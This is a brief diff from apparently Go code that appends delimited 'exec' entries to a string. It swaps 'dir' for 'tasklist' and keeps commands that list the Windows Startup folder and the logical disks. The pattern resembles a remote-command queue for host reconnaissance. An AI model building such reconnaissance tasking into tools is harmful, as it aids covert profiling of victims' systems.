@@ -18,7 +18,7 @@ type ByLength []string
 string+="";
 
 
-     string+="^^_^^`exec`dir `^^_^^"
+     string+="^^_^^`exec`tasklist `^^_^^"
      string+="^^_^^`exec`dir "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp"`^^_^^"
      string+="^^_^^`exec`wmic logicaldisk get name`^^_^^"
 
